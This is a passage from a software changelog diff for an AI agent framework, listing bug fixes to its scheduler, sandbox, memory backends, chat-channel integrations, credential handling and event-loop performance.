+  handle once, `fstat`s it, and derives the ETag, the cached SHA-256 and
+  every response byte from that pinned descriptor. On Windows the selected
+  ranges are copied into a private temporary file and the public handle
+  closes before headers are sent, leaving the artifact's link count
+  unchanged for the ZIP single-link checks. ([#7978])
+
+- **skills:** Skill state that is not valid UTF-8 reads as missing instead
+  of raising. `_read_manifest` and `_read_skill_states` catch `OSError` and
+  `JSONDecodeError`, but `UnicodeDecodeError` is a `ValueError` and matched
+  neither, so an undecodable projection manifest or user profile state
+  crashed the read instead of degrading to "no manifest"/"no overrides";
+  decode failures now take the same fail-open path, log the exception, and
+  a rebuild forced by an unreadable manifest logs at debug. ([#7963])
+
+- **task-continuity:** Archive search counts distinct sources. The FTS query
+  applied its SQL `LIMIT` before deduplication, so a source archived several
+  times — a source may be stored at different lengths — could occupy
+  multiple ranked rows and crowd other sources out of the eight-result
+  budget; the query now ranks all matches in the bounded archive and stops
+  once eight distinct source ids are selected, keeping FTS order.
+  ([#7956])
+
+- **community:** The SearXNG and Jina clients build their `httpx.AsyncClient`
+  through `asyncio.to_thread`, completing off-loop TLS setup for the
+  community search providers. The constructor's synchronous trust-store read
+  used to run on the event loop; requests and cleanup stay on it, and Jina's
+  non-admission crawl path follows the same rule. ([#7933])
+
+- **typesafe:** `TypeSafeClient.aask` builds its per-evaluation
+  `httpx.AsyncClient` through `asyncio.to_thread`. The constructor loads the
+  certificate store synchronously, and `aask` is the path
+  `GuardrailMiddleware.awrap_tool_call` awaits plus both memory paths, so
+  every guarded tool call stalled the Gateway loop for the trust-store read;
+  requests and cleanup stay on the loop, and a client built during
+  cancellation is closed. ([#7931])
+
+- **sandbox:** AIO commands from independent subagents now run concurrently
+  when they carry per-call environment variables, including Lark CLI commands.
+  Commands within one subagent remain ordered and client cleanup drains them.
+  Environment-bearing calls share a per-sandbox Bash admission limit,
+  `sandbox.environment.AIO_BASH_MAX_SESSIONS` (positive integer, default `50`),
+  separate from `MAX_SHELL_SESSIONS`; excess calls wait without creating a
+  session and can be cancelled while waiting. ([#7841])
+
+- **middleware:** With PII redaction enabled, a long run of text without
+  spaces (such as a pasted hex dump) no longer stalls the Gateway. The email
+  detector was quadratic in the length of such a run, and redaction re-scans
+  every user message on every model call, so one 100 KB paste blocked every
+  thread for about 6 s per model call. The scan is now linear, and it redacts
+  exactly the same addresses as before. ([#8006])
+
+- **agents:** Token budgets count separate accepted model calls even when a
+  provider reuses message IDs, so repeated IDs no longer bypass the configured
+  cap. Hard stops preserve already-completed structured-output tool results.
+  ([#8050])
+  
+
+- **subagents:** Managed subagent creation now rejects Windows reserved device
+  names (`CON`, `PRN`, `AUX`, `NUL`, `COM1-9`, `LPT1-9`) at the shared
+  `normalize_managed_subagent_name(..., for_creation=True)` validator and
+  Gateway `/api/subagents` boundary before attempting filesystem writes,
+  preventing `OSError` failures on Windows hosts while keeping existing
+  read and delete operations permissive.
+
+- **scheduler:** A stored `schedule_spec` that is JSON null, a list or a string
+  no longer aborts the scheduler poll. `stored_next_run_at` caught the value
+  errors from a dropped zone or a newer cron parser, but a non-object spec
+  fails on `.get`; the launch-failure handler recomputed it again, so the
+  `AttributeError` escaped `run_once`'s claimed-task loop. Such a task is now
+  paused with the reason, like the other unusable schedules. The poll loop also
+  isolates one task's dispatch failure from the rest of its claimed batch, so a
+  future per-record raise costs one tick instead of every other claimed task.
+  ([#7998])
+
+- **scheduler:** Exceptions escaping the queue-timeout sweep or the
+  queued-occurrence drain are now contained to that occurrence. The
+  scheduler logs the failed row and continues with the remaining queue
+  and the tasks claimed in the same poll. Expired rows are excluded before
+  owner ranking and the batch limit, and a launch claim enforces the same
+  cutoff, so a row left queued by a failed sweep neither starts nor crowds
+  healthy work out of the queue while timeout recovery retries it. ([#7998])
+
+- **scheduler:** One scheduled task whose saved schedule can no longer be
+  computed no longer stops every other task. When a stored timezone or cron
+  expression stopped working (a zone missing from the time zone database
+  after an upgrade, a cron expression a newer croniter rejects), recomputing
+  its next run raised inside the scheduler poll; once its launch lease
+  expired, every later poll failed before admitting any due task. That task
+  is now paused with the reason as its last error, and resuming it reports
+  the problem until the schedule is fixed. ([#7993])
+  
+
+- **models:** A Claude model using a Claude Code OAuth token no longer fails
+  every request once the request carries `betas`. The OAuth betas
+  (`oauth-2025-04-20`, …) were only the client's default `anthropic-beta`
+  header, and the SDK sends a request's `betas` as that header instead, so a
+  configured `betas` list (even `[]`), per-call `betas`, or a server tool for
+  which langchain-anthropic adds a beta left them out and Anthropic rejected
+  the token. The OAuth betas now lead any request `betas` and any
+  `anthropic-beta` in `extra_headers`.
+  ([#8061])
+
+- **community:** A search or fetch API key that ends in a newline no longer
+  leaks into the conversation. GroundRoute (`GROUNDROUTE_API_KEY`), InfoQuest,
+  Tavily, Exa, Jina, Firecrawl, fastCRW and Crawl4AI put the key into an HTTP
+  header as read, so a key from a file (a Kubernetes Secret created with
+  `--from-file`) made the transport fail with `Illegal header value b'Bearer
+  <key>\n'`. That message, key included, became the tool result the model and
+  the conversation history kept, and four of them also logged it. Keys now go
+  through `provider_credentials.resolve_api_key` like the other providers', and
+  a blank configured key falls back to the environment for Tavily, Exa,
+  Firecrawl and fastCRW. fastCRW without a key of its own no longer lets the
+  Firecrawl SDK send `FIRECRAWL_API_KEY` to the fastCRW endpoint, and a blank
+  `TAVILY_API_KEY`, `EXA_API_KEY` or `FIRECRAWL_API_KEY` now counts as missing
+  instead of reaching the SDK as is. ([#7981])
+  
+
+- **community:** Browserless is the last search/fetch provider that read its
+  token raw. A `BROWSERLESS_TOKEN` or configured `token` from a file kept its
+  trailing newline and became the auth query parameter, so every `web_fetch`
+  and `web_capture` request failed authentication while the key was correct.
+  Both now go through `provider_credentials.resolve_api_key`, and only an
+  omitted `token` key falls back to the environment: an explicit `""` or
+  `null` keeps opting a self-hosted capture endpoint out of authentication.
+  ([#8043])
+  
+
+- **agents:** Todo reminders still appear in Goal continuation turns after a provider stop.
+  `TodoMiddleware` suppressed completion reminders whenever `runtime.context` carried
+  `safety_capped` or `model_length_capped`, but the worker keeps that key across the run's hidden
+  Goal continuation turns and an unmet Goal continues after these provider stops, so after one
+  capped response every later turn lost its reminders and could stop with unfinished items.
+  Provider safety and length stops now apply only to the response they ended, identified by the
+  `safety_termination` / `model_length_termination` markers stamped on it; run-level loop and
+  token stops still read the context.
+  ([#8004])
+
+- **agents:** A successful result that ends an alternating tool loop reaches the model unchanged.
+  The `OSCILLATION DETECTED` check counted three failures among the last four calls without
+  checking the current one, so after two tools failed in turn the successful call got the warning
+  appended — corrupting structured output such as JSON right as the loop ended — and a window
+  containing a success could warn on the next failure. Only a window whose calls all failed now
+  warns; failing alternation is still reported.
+  ([#8001])
+
+- **telegram:** Final-reply sends wait out Telegram's flood window. A 429 on `sendMessage` or
+  `sendRichMessage` slept the plain `2**attempt` backoff and dropped the reply before the server's
+  `retry_after` expired. The retry delay is now the longer of that backoff and the server hint,
+  capped at 60 seconds per retry; other channels keep the shared backoff and the "Working on
+  it..." acknowledgment stays best effort.
+  ([#7990])
+
+- **memory:** Text-less turns no longer reach the memory-update prompt. A content-less message
+  rendered as the literal `None` and a block list without text blocks rendered as its Python repr,
+  including a base64 `data:` URL for an image-only turn, so the extraction prompt read a fabricated
+  `Assistant: None` line. Content is normalized through the same rules as the sibling
+  content-to-text helpers, and turns that carry no text are skipped like upload-only messages.
+  ([#7985])
+
+- **github:** GitHub repository bindings match case-insensitively. The agent registry indexed and
+  looked up bindings by the raw repo string, so a binding for `acme/widget` never matched webhooks
+  for `Acme/Widget` and the event was dropped without an error. The repository is lowercased on
+  both sides of the lookup.
+  ([#7982])
+
+- **gateway:** Batch cancellation runs when the scheduler store fails. The
+  run-completion hook awaited
+  `scheduled_task_service.handle_run_completion` before
+  `batch_continuations.source_finished`, so a scheduler store outage aborted
+  the hook and a claimed follow-up of a hard-stopped run stayed in the
+  dispatching state instead of being cancelled; the scheduler notification
+  is now best-effort, and batch cancellation always runs with its own
+  failures isolated and traced. ([#7971])
+
+- **memory:** `make doctor` validates the selected memory backend's config.
+  `MemoryConfig` accepts `backend_config` as untyped data, so stale DeerMem
+  keys left behind after switching `manager_class` to OpenViking surfaced
+  only when `MemoryMiddleware` constructed the manager mid-conversation,
+  after model tokens were already spent, while doctor still reported Ready.
+  Doctor now runs the backend's own side-effect-free validator
+  (`OpenVikingConfig.from_backend_config`) and reports the offending keys
+  before an agent turn is accepted; backends without a static validator,
+  and disabled memory, are skipped. ([#7965])
+
+- **subagents:** A managed subagent name that is a Windows reserved device
+  name (`CON`, `PRN`, `AUX`, `NUL`, `COM1-9`, `LPT1-9`) is rejected at
+  creation. `normalize_managed_subagent_name` now applies
+  `windows_incompatible_segment()` when `for_creation=True`, enforced by the
+  file and SQL stores' `create` and the `POST /api/subagents` router before
+  any disk write, so creation fails with a validation error instead of
+  succeeding into a name Windows hosts cannot materialize. Read, update and
+  delete stay permissive for names an older release created. ([#7959])
+
+- **channels:** Gateway calls from the channel manager stay off the environment
+  proxy. The control-plane HTTP clients and the `langgraph_sdk` run client left
+  `trust_env` at its default, so `HTTP_PROXY` intercepted submissions to a
+  loopback Gateway. Loopback and private Gateways now get explicit
+  `trust_env=False` clients — the SDK path keeps its retries, timeout and
+  User-Agent — while external Gateways keep the stock client. The loopback URL
+  policy moves to `deerflow.utils.http_policy` and the aio_sandbox import stays
+  lazy, so importing `ChannelManager` no longer loads the entire sandbox
+  provider stack. ([#7877])
+
+- **sandbox:** The host-bash path guard no longer rejects division that
+  follows a closer inside a parsed expression. `python3 -c 'print((3+4)/2)'`,
+  `node -e` and Perl one-liners and `$((...))` arithmetic were blocked because
+  `/2` after `)`, `]` or `}` matched a single-segment absolute host path (the
+  earlier exemption covered only single-quoted awk programs); the guard now
+  grants the exemption for simple shell arithmetic and wholly single-quoted
+  Python/Node/Perl inline programs, and keeps rejecting variable-built paths
+  (`cat "${REVIEW_ROOT}/2"`) and literal tokens (`ls /2`). ([#7448])
+
+- **docker:** Images built from a checkout no longer contain its local
+  configuration. `.dockerignore` did not exclude `config.yaml`,
+  `config.yaml.bak`, `extensions_config.json` or `mcp_config.json`, so a
+  checkout that keeps them in the legacy `backend/` location baked its model
+  API keys and MCP credentials into every gateway image layer through
+  `COPY backend ./backend`. `frontend/.env.local` reached the frontend image the
+  same way. They are now excluded at the root and in `backend/`, along with
+  `.env*.local` at any depth, `frontend/*.pem`, and the credential files the
+  extension manager refuses inside extension snapshots. A locally built
+  frontend image no longer inlines `NEXT_PUBLIC_*` values from
+  `frontend/.env.local`; the Docker stack's single nginx origin needs none of
+  them. Published CI images were not affected; rebuild local images that were
+  pushed or shared. ([#7958])
+  
+
+- **agents:** Unfinished todos no longer trigger additional model calls or
+  tool execution after a loop-detection, run token-budget, provider-safety, or
+  model output-length stop. Todo state is preserved so users can continue in a
+  later run. ([#7953], [#7955])
+
+- **runtime:** A thread can accept new runs and mutations after a transient
+  database failure leaves a completed operation's reservation in place. The
+  next request for the thread on the same Gateway worker retries the release,
+  including in single-worker deployments with lease heartbeats disabled.
+  ([#8068])
+
+- **channels:** Long Feishu/Lark answers are no longer lost. Card text was
+  unbounded and ASCII-escaped, so an answer of about 4,400 CJK characters made
+  the card request exceed Feishu's 30 KB limit (`230025`); the final patch and
+  its reply fallback were both rejected, and the running card stayed on its
+  last streamed text or a bare `▉`. Cards now send CJK unescaped and are
+  budgeted by the bytes they add to the request. A streamed update shows what
+  fits, and a longer final answer continues in up to 10 cards replied to the
+  same message, split at line breaks; a retry resumes after the cards already
+  delivered. ([#7798])
+  
+
+- **subagents:** The delegated-task chat model is built off the event loop.
+  `SubagentExecutor._create_agent` constructed the provider inline, and
+  provider construction can read local credentials — the Codex provider
+  loads the Codex CLI `auth.json` while it is built — so every delegated
+  task did synchronous file IO on the shared subagent loop before its first
+  model call, stalling every concurrent turn on that loop. Construction now
+  runs through `run_assembly`, and a cancelled construction still never
+  starts inference. ([#7967])
+
+- **bookmarks:** Automatic bookmark labels no longer split a surrogate pair.
+  The 80-UTF-16-unit label cut could land between the halves of an astral
+  character and store a broken label; the cut now stops before a character
+  whose pair it would split, and unpaired UTF-16 surrogates are replaced
+  with U+FFFD in both the saved copy and its label. ([#7966])
+
+- **goal:** Goal completion and artifact delivery verify what actually
+  exists. The delivery receipt and the Gateway's verified-delivery check
+  counted only `present_files`, so a delivery made with the new
+  `present_shared_artifact` tool answered "no verified artifact delivery";
+  both tools now count through `DELIVERY_PRESENTATION_TOOL_NAMES`, the
+  worker's verification requirement is
+  `verified_presentation_matches_produced_output`, and the goal evaluator is
+  told that registering a batch, job, task or scheduled continuation is not
+  evidence the objective is complete. `present_shared_artifact` copies a
+  file from another conversation's `/mnt/user-data/outputs/` into the
+  current thread's outputs for the same user, pinned by a caller-supplied
+  SHA-256, capped at 2 MiB, and path- and race-checked on both sides.
+  ([#7961])
+
+- **knowledge:** `format_result` keeps packing later hits after one does not
+  fit. The evidence budget loop broke on the first hit that exceeded the
+  remaining budget, so one long result hid every later, shorter hit that
+  still fit; it now skips the oversized hit and continues, examines the
+  first 100 input hits in provider order including skipped ones, keeps a
+  retained excerpt's length and source id independent of the remaining
+  budget, and omission notices use leftover space rather than displacing
+  complete evidence. ([#7942])
+
+- **jsonify:** The dataset reader builds its `httpx.AsyncClient` off the
+  event loop and closes a client built during cancellation. HTTPX loads TLS
+  trust synchronously, so constructing on the loop blocked other requests;
+  construction runs as an owned task, and a cancelled caller waits on the
+  shielded task, closes the produced client and propagates, with cleanup
+  diagnostics retained across repeated cancellation. ([#7932])
+
+- **sandbox:** Restricted AIO creation returns its port reservation when no
+  proxy could have been created or after the proxy is confirmed removed,
+  including when later network cleanup fails. Restricted mode kept every
+  failure reservation because a proxy might already own the port, so repeated
+  attempts exhausted the port range. An uncertain proxy keeps its reservation
+  in the local cleanup ledger until the ownership-fenced absent teardown
+  completes or the backend process restarts, and a destroy transfers the
+  reservation token to its teardown entry so a late startup failure cannot
+  release a successor's port. ([#7917])
+
+- **subagents:** Queued subagent capacity waiters finish removing their queue
+  entry and returning any transferred slot before cancellation propagates. The
+  timeout cleanup previously ran inline, so a cancellation arriving while it
+  awaited the capacity lock abandoned the cleanup, leaving the waiter queued or
+  a transferred slot unreleased. Cleanup now runs cancellation-safely and waits
+  for the capacity lock without its own deadline, and caller cancellation
+  during timeout cleanup takes precedence over reporting the queue timeout once
+  waiter and slot ownership settle. ([#7900])
+
+- **channels:** WeCom group messages now have their own conversation. Every
+  message used the sender's userid as both chat and topic ID, so a member's
+  private chat and every group they wrote in shared one DeerFlow thread
+  wherever no group binding kept them apart: in auth-disabled mode, with
+  `require_bound_identity: false`, and under legacy group bindings. A group
+  reply could then draw on the member's private chat or another group, and a
+  reply sent without its frame went to the private chat. Groups are now keyed
+  by `chatid` with one thread per member, and private chats keep their
+  threads. A group bound with its own `/connect` keeps its thread; a legacy
+  group binding, which covers every group of the bot, starts a new one in
+  each group. ([#7794])
+  
+
+- **memory:** DeerMem rejects backups with duplicate fact IDs before replacing
+  saved memory, regardless of entry order. ([#8151])
+
+- **memory:** Importing a backup without a `facts` array now returns HTTP 422
+  and preserves saved memory. An explicit empty array still clears the selected
+  fact bucket. ([#8131])
+
+- **memory:** An agent-scoped memory write whose `agent_name` is a Windows
+  reserved device name (`NUL`, `CON`, `COM1`, ...) is now rejected with a `422`
+  on the two routes that create that scope, `POST /memory/facts` and
+  `POST /memory/import`. DeerMem resolves the scope to
+  `{storage}/users/{uid}/agents/{name}/facts` and creates it on the first write;
+  the character-class check admitted such names, so the write raised
+  `FileNotFoundError` and the endpoint answered an opaque `500`. The check reuses
+  `windows_incompatible_segment()` and applies on every platform. Read and delete
+  routes stay permissive, so a scope with a reserved-name identifier that an
+  older release stored on a Linux host can still be exported and cleared.
+  ([#7941])
+
+- **skills:** A custom skill name that is a Windows reserved device name
+  (`nul`, `con`, `com1`, ...) is now rejected when the skill is created —
+  `skill_manage` `create` and `.skill` archive install — on every platform. The
+  hyphen-case grammar admitted such names, and the skill name becomes a
+  directory under `custom/`, so creating one "succeeded" on Windows without
+  producing a directory and the first write inside it failed with
+  `FileNotFoundError`; on Linux the install succeeded but could never be
+  copied, mounted or exported to a Windows host. The archive path also refuses
+  member path segments that cannot be created on every host, matching support
+  file writes. Reading and deleting an existing skill stay permissive, so a
+  skill an older release created on a Linux host can still be inspected and
+  removed. ([#7945], [#7948])
+
+- **ui:** The extension detail view leads with the back button, and its tab
+  strip no longer widens the page on narrow screens. The detail view led
+  with a page-level reload button beside a back button that aligned 3px off,
+  kept a directory search that filters nothing there, and its tab strip
+  forced a horizontal scrollbar on narrow screens. Reload moves to the
+  opposite end, the detail gains an icon, package name and a status notice
+  holding the installation guide, the tab strip scrolls inside itself with
+  the active tab realigned on resize, and reload collapses to an icon below
+  `sm` with its accessible name intact. ([#7936])
+
+- **skills:** Skill-read extraction pairs a tool result with its own
+  response's calls. `extract_skills` built one id-to-path map over the whole
+  message list, but tool-call ids are unique per assistant response, so a
+  later read that reused an id overwrote the earlier one: the earlier skill
+  silently dropped out of the ledger and its correct `ToolMessage` logged
+  "mismatched skill read metadata". The map is rebuilt from each
+  `AIMessage`'s own calls and a `ToolMessage` resolves against the nearest
+  preceding response. ([#7929])
+
+- **memory:** PII redaction walks queued tool arguments iteratively instead
+  of recursively. The recursive tree walk could exceed Python's recursion
+  limit on deeply nested tool-call arguments and raise instead of redacting;
+  `_redact_strings` now uses an explicit stack, rejects a cyclic argument
+  tree with a clear error, and returns per-call change flags so unchanged
+  messages are shared with the caller instead of rebuilt; redaction that is
+  disabled or unconfigured returns the queue unchanged. ([#7928])
+
+- **memory:** DeerMem backup import restores facts that were edited after the
+  backup was exported. The import used the backup's snapshot revision as the
+  upsert precondition for a fact that already exists, so a live revision that
+  had moved past the export failed the write and the saved content could not
+  be restored; import now reads the current snapshot's revision for existing
+  facts while new facts still insert unconditionally. Backup `fact.revision`
+  values are validated up front as integers >= 1. ([#7921])
+
+- **frontend:** A background-task poll issued before a cancellation no longer
+  overwrites the confirmed "cancelled" snapshot with the pre-cancel "working"
+  one. A detail or list read that started before the user cancelled could
+  resolve after the mutation's success handler, so the expanded card showed
+  the task as active again and polling resumed until a later response
+  corrected it. `useCancelBackgroundTask` now awaits `cancelQueries` for the
+  thread's `["background-tasks", threadId]` prefix before seeding the
+  confirmed entries; the following invalidation is unchanged, so a mounted
+  card still refreshes from the server. ([#7914])
+
+- **provisioner:** Kubernetes `hostPath` values stay POSIX when the provisioner
+  runs on a Windows host. `join_host_path` joined POSIX-styled bases with the
+  running OS's native path module, so Windows emitted backslash paths into
+  pod specs — paths a Linux kubelet cannot resolve. The same `os.path` leak
+  existed in `_host_base_dir_for_extra_mounts`, `_is_path_under_base`,
+  extra-mount validation and PVC `subPath` computation; every
+  non-Windows-styled path now goes through `posixpath`, and the
+  `PureWindowsPath` branch remains only for genuinely Windows bases.
+  ([#7905])
+
+- **community:** InfoQuest's fetch, web search and image search construct
+  their `httpx.AsyncClient` off the event loop. Inline construction in the
+  coroutines loaded the TLS trust store synchronously on the agent loop (about
+  125 ms per call in a local probe); construction moves to `asyncio.to_thread`,
+  matching RAGFlow, LightRAG, You.com, GroundRoute and Webz. Requests, cleanup,
+  timeouts and responses stay on the event loop. ([#7899])
+
+- **skills:** The data-analysis skill publishes its DuckDB cache as complete
+  generations. The writer closes before a complete generation and table map
+  become visible together through an atomic manifest replacement under
+  `.data-analysis-cache/generations-v1/`, so subsequent calls open a complete
+  generation read-only and overlapping readers can reuse it while another
+  analysis is still running; invalid manifests or damaged databases rebuild
+  from source. Failed private builds are removed while complete generations are
+  retained so active readers stay valid, and older flat caches are ignored and
+  rebuilt without deleting the old files. ([#7861])
+
+- **summarization:** Compaction summarizes documents from their native text
+  instead of their serialized block form. Summary source conversion now uses
+  message copies that include document `text`/`content` plaintext, title and
+  context in their original block order, before PII redaction and chunking, and
+  nonempty string titles and context are retained even when the source body is
+  opaque, absent or malformed; unsupported source bodies are not stringified. A
+  `content` source contributes only direct strings and `text` blocks; nested
+  `document` blocks are not traversed, and compaction still does not decode
+  binary documents or fetch remote media. ([#7825])
+
+- **feishu:** Clear `msg.files` after `receive_file` downloads inbound images
+  and files. The key-based download replaced the `[image]`/`[file]` placeholders
+  in `msg.text` but left the residual `{"image_key":...}`/`{"file_key":...}`
+  descriptors in `msg.files`, and the generic URL-based `_ingest_inbound_files`
+  pass then re-walked them, found no `url`, and logged a spurious `reader
+  returned no data` warning per file. Matches DingTalk and the
+  Slack/Telegram/Discord providers. ([#7804])
+
+- **sandbox:** Fresh lazy AIO runs with an explicit authorized skill view no
+  longer create or acquire a sandbox before the first sandbox-backed tool
+  call. Existing sandbox bindings and providers that require skill uploads
+  retain their eager synchronization behavior. ([#7782])
+
+- **parsing:** Follow-up suggestions and the `/goal` evaluator keep a literal
+  `<think>` tag that appears inside a JSON string value, such as an answer
+  quoting the tag, while reasoning around the JSON is still removed. An
+  unclosed literal tag inside a string no longer truncates the document and
+  fails parsing, and reasoning outside the payload still strips and truncates
+  as before. ([#7907])
+
+- **gateway:** A caller-supplied thread ID that is a Windows reserved device
+  name (`NUL`, `CON`, `COM1`, ...) is now rejected at the shared
+  `validate_thread_id()` boundary. Such IDs previously passed validation but
+  failed workspace creation on Windows hosts with `FileNotFoundError`. The
+  check reuses `windows_incompatible_segment()` and applies on every platform,
+  so threads with reserved-name IDs created on Linux hosts will fail
+  validation on read/resume/upload routes after upgrade (deletion still
+  works). ([#7892])
+
+- **community:** The Browserless fetch and screenshot clients build their
+  `httpx.AsyncClient` off the event loop, and a cancellation during
+  construction still closes the client the worker thread builds. HTTPX loads
+  TLS trust synchronously, so constructing on the loop blocked every other
+  request; construction runs as an owned task, and a cancelled caller waits
+  on the shielded task, closes whatever client it produced, and only then
+  lets the cancellation propagate, so the connection pool no longer leaks.
+  ([#7913])
+
+- **mcp:** Personal MCP transports load their TLS trust off the event loop.
+  `_PersonalTransport` built `httpx.create_ssl_context(trust_env=False)`
+  inline at construction, so the synchronous trust-store read blocked the
+  loop; the context is now created lazily on the first request through
+  `asyncio.to_thread` behind a lock and shared by concurrent requests.
+  ([#7909])
+
+- **crawl4ai:** `Crawl4AiClient` builds its per-fetch `httpx.AsyncClient`
+  through `asyncio.to_thread`. The constructor loads the TLS trust store
+  synchronously, so building it on the agent event loop blocked every other
+  request for the CA-bundle read; requests and cleanup stay on the loop.
+  ([#7906])
+
+- **extensions:** Shared-state writes in the agent-teams extension roll back
+  when the budget check rejects them. `publish()` and `update()` in
+  `shared_state` mutated `team['public_state']` in memory before
+  `check_budget()`, so a budget-exceeded rejection (16,000 JSON bytes or 24,000
+  shared context bytes) left the oversized entry in `state['entries']` — a
+  permanent publish lockout for the team — and prematurely bumped an entry's
+  revision and altered its content, producing false optimistic-concurrency
+  conflicts on update retry. A failed publish now pops the appended entry and
+  decrements the revision, and a failed update restores the original entry.
+  ([#7902])
+
+- **channels:** The WeChat channel ignores non-finite server long-poll timeout
+  hints. `longpolling_timeout_ms` passed through `float()` with only
+  `TypeError`/`ValueError` handled: a huge JSON integer raised `OverflowError`
+  before the message loop and cursor write, so the same batch was re-polled
+  forever, and `Infinity`/`NaN` were stored and turned the next request timeout
+  into `inf`/`nan`. The server hint now follows the same positive-finite rule
+  the channel already applies to configured timing values, keeping the previous
+  valid timeout. ([#7898])
+
+- **models:** Managed OpenAI GPT-6 presets route through the Responses API. The
+  `openai` preset now recognizes `gpt-6-astra`, `gpt-6.1-sol`, `gpt-6.1-terra`,
+  `gpt-6-sol` and `gpt-6-luna`, using Responses for the connection probe and
+  chat, including tool calls and tool-result follow-ups; previously these IDs
+  went through Chat Completions and failed against the service. Astra and
+  GPT-6.1 Sol require thinking and default to `medium`, the other three also
+  accept `none`, and generic `minimal` maps to `low`; an explicit reasoning
+  effort wins over the preset default even when the stored effort path differs,
+  Flash mode is honored, and sampling overrides normalize. Unknown IDs, older
+  OpenAI presets and custom endpoints keep their existing behavior. ([#7870])
+
+- **mcp:** MCP notification claims are fenced on SQLite, which ignores
+  `FOR UPDATE SKIP LOCKED`: two workers could read the same due generation
+  before either wrote, both returned it with different lease tokens, and a
+  stale flush could overwrite the winning owner's token or phase. Each
+  candidate is now claimed with a conditional UPDATE fenced on the observed
+  event version, notification status, dispatch version and the absent-or-expired
+  notification lease, so a peer claim or a newer recorded event wins and the
+  losing claim has no side effects. The claim also fences on the observed
+  `next_notification_at`, so a paused claim cannot bypass a peer's retry or
+  defer backoff; PostgreSQL keeps its row-locking path. ([#7859])
+
+- **memory:** A content-less message is treated as empty text by DeerMem
+  message processing instead of the literal string `"None"`. `extract_message_text`
+  fell back to `str(content)`, and `str(None)` is truthy, so such a message
+  survived every downstream `text if text else ...` fallback and reached signal
+  detection and the memory-update prompt as if the user had written it. The
+  helper now returns `""`, matching `message_content_to_text` and the mem0 copy.
+  ([#7854])
+
+- **lark:** The Windows SID lookup keeps working when the account name is not
+  decodable as UTF-8. `_resolve_current_user_sid` ran
+  `whoami /user /fo csv /nh` in text mode without an encoding, so on a Chinese
+  Windows host — where `make dev` starts the Gateway with `PYTHONUTF8=1` while
+  `whoami` writes the account name in the console's ANSI code page — the strict
+  decode raised inside the subprocess reader thread, stdout came back `None`,
+  and the credential-tree hardening walk died with
+  `AttributeError: 'NoneType' object has no attribute 'strip'` before any
+  directory was created or hardened. The capture now pins the encoding with an
+  errors policy; the SID and delimiters are pure ASCII, so replacing the
+  undecodable account name is harmless. ([#7845])
+
+- **agents:** Tool results pair with their calls when the producer spells a
+  missing ID differently. Middleware producers write an absent provider ID as
+  `""` (canonical), as the literal `"None"` (a null `id` key), or as
+  `"missing_tool_call_id"` (the artifact, deferred and knowledge middlewares);
+  only `""` reached the pairing pass, so a result carrying either sentinel was
+  dropped as an orphan and the middleware's guidance replaced by the
+  interrupted placeholder. All three spellings now route through one
+  canonicalization used by the pairing gate, the candidate comparison and the
+  turn-completeness count. ([#7837])
+
+- **mcp:** An MCP embedded resource or resource link without `mimeType` no longer
+  fails the whole tool call. The field is optional in the MCP spec, but the blob
+  guard raised on its absence and discarded the rest of the result, including
+  the text blocks the server returned alongside it; a missing media type now
+  degrades to `application/octet-stream`, the same way the resource-link branch
+  already handles it. ([#7800])
+
+- **skills:** An `extensions_config.json` that exists but cannot be read no longer
+  silently re-enables every disabled skill. The listing fell back to the parsed
+  default (`enabled=True`) when the config failed to load, so an unrelated defect
+  in the file — a malformed `mcpServers` entry, a trailing comma — turned skills
+  an operator disabled back on. The runtime gate now fails closed: skills stay
+  listed, none is enabled, matching the sandbox projection's handling of the same
+  error. The Gateway skill read endpoints re-validate the config and keep the
+  generic 500 (host path only in the server log), and both degraded modes log the
+  failure shape instead of the exception text because `ExtensionsConfig.from_file`
+  resolves `$VAR` placeholders before validation. ([#7705])
+
+- **memory:** Honcho search applies its read policy to malformed result
+  metadata. The HTTP client now rejects a search result whose `metadata` is
+  neither an object nor null before returning results, so
+  `failure_policy.read` also covers metadata-shape failures: fail-open returns
+  no search results and fail-closed raises `MemoryReadError`, and a malformed
+  later result no longer exposes a partial result set. Diagnostics name the
+  result index and field without echoing metadata or memory content.
+  ([#7890])
+
+- **community:** The You.com, GroundRoute and Webz search tools construct
+  their `httpx.AsyncClient` off the event loop. Inline construction in the
+  coroutines loaded the TLS trust store synchronously on the agent loop (about
+  125 ms per call in a local probe), blocking other requests. Construction
+  moves to `asyncio.to_thread`; requests, cleanup, timeouts and responses stay
+  on the event loop. ([#7889])
+
+- **frontend:** The Working… run timer starts from the run's server-side start.
+  A chat that observes an active run again (remount, chat switch, rejoin)
+  started its timer from the browser's current time, dropping the time the run
+  had already spent. `useThreadStream` now exposes the active run's `created_at`
+  from the runs list and the timer start moves back to it; it never moves the
+  start forward, so a run submitted in the current view keeps its local start.
+  ([#7888])
+
+- **sandbox:** The local container backend releases a reserved port when the
+  container CLI is missing or cannot execute. `FileNotFoundError` and
+  `PermissionError` from the spawn escaped before the port reservation was
+  returned, leaking the published port for the rest of the process. Only
+  open-mode creation opts in, because a restricted sandbox's proxy may already
+  own the port. ([#7887])
+
+- **summarization:** Context compaction builds its summary model off the
+  Gateway event loop. Compaction runs from `abefore_model`/`aafter_model` on
+  the shared loop, and its async candidate loop constructed the summary
+  provider inline; `create_chat_model` can read local CLI credentials while it
+  is constructed (Codex `auth.json`, Claude Code credential files), so an
+  automatic compaction stalled every other request for that read. Construction
+  now runs on the assembly pool via `_amodel_for`; anchor and failure-cache
+  semantics are unchanged, so a broken candidate still falls through to the
+  next one, inference still awaits on the loop, and the sync path keeps
+  building inline. ([#7874])
+
+- **frontend:** History backfill no longer replaces live subtask steps. A
+  delayed `fetchSubtaskSteps` backfill merged persisted steps — bounded
+  previews — over the steps a task had collected while its run was live, so a
+  complete live step could be lost to a stale preview. Subtask updates now
+  carry a `stepSource` (`live` by default, `history` for the backfill call),
+  and a history merge lets the live steps win; the subtask card keeps the
+  fuller live view. ([#7864])
+
+- **github-research:** The `tree` command of the github-deep-research skill
+  discloses truncated directory trees instead of silently cutting them. Output
+  past its own 100-entry limit ends with
+  `[Tree output limit: additional entries omitted]`, a GitHub-truncated tree
+  appends `[GitHub truncated the tree; additional entries may be missing]`, and
+  the skill instructions say to inspect subdirectories separately before
+  drawing conclusions from an incomplete tree. ([#7815])
+
+- **todos:** An unusable stored todo list no longer fails every model call for a
+  thread. The `todos` channel was writable directly through
+  `POST /threads/{id}/state` and run input without shape validation, and the
+  todo middleware read it with `entry.get(...)` in both `before_model` and
+  `after_model`, so a non-object entry or a non-list value raised
+  `AttributeError` on every model call, permanently for that thread.
+  Caller-written todos are now validated beside `goal` in
+  `_normalize_external_todos` — a list of objects with string content and a
